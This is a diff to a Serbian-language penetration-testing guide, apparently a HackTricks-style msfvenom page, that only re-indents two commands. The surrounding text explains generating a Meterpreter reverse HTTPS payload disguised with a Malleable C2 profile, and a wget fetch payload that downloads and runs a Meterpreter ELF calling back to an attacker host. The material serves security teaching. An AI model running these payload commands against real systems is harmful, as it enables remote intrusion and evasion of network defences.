@@ -32,8 +32,8 @@ Ovde prikazane zastavice biraju nedozvoljene karaktere, izlazni format, encoder 
 Metasploit 6.5 je dodao opciju `MALLEABLEC2` staged i stageless reverse HTTP(S) Meterpreter payload-ima. Profil može da izmeni URI-je, user agente, zaglavlja zahteva/odgovora, smeštanje connection-ID-ja i podržane kodiranja/wrapper-e tela. I generisani payload i njegov handler moraju učitati **isti lokalni profil**. Početni zahtev staged payload-a za Meterpreter stage nije oblikovan, zato koristite stageless payload, kao što je `windows/x64/meterpreter_reverse_https`, kada i prvi zahtev mora da odgovara profilu.<sup>[[3]](#references)</sup>
 ```bash
 msfvenom -p windows/x64/meterpreter_reverse_https \
-LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
--f exe -o reverse_https.exe
+  LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
+  -f exe -o reverse_https.exe
 ```
 Konfigurišite matching handler sa identičnim payload-om i profilom:<sup>[[3]](#references)</sup>
 ```text
@@ -157,8 +157,8 @@ Fetch payloads generišu komandu koja omogućava dostupnom target utility-ju da 
 Na primer, generišite Linux `wget` komandu koja preuzima x64 Meterpreter payload sa porta 8080 i povezuje ga nazad na port 4444:<sup>[[2]](#references)</sup>
 ```bash
 msfvenom -p cmd/linux/http/x64/meterpreter/reverse_tcp \
-FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
-LHOST=10.10.10.10 LPORT=4444 -f raw
+  FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
+  LHOST=10.10.10.10 LPORT=4444 -f raw
 ```
 Pokrenite **fetch handler** sa istim podešavanjima; on hostuje generisani ELF i takođe pokreće handler za posluženi Meterpreter payload:<sup>[[2]](#references)</sup>
 ```text
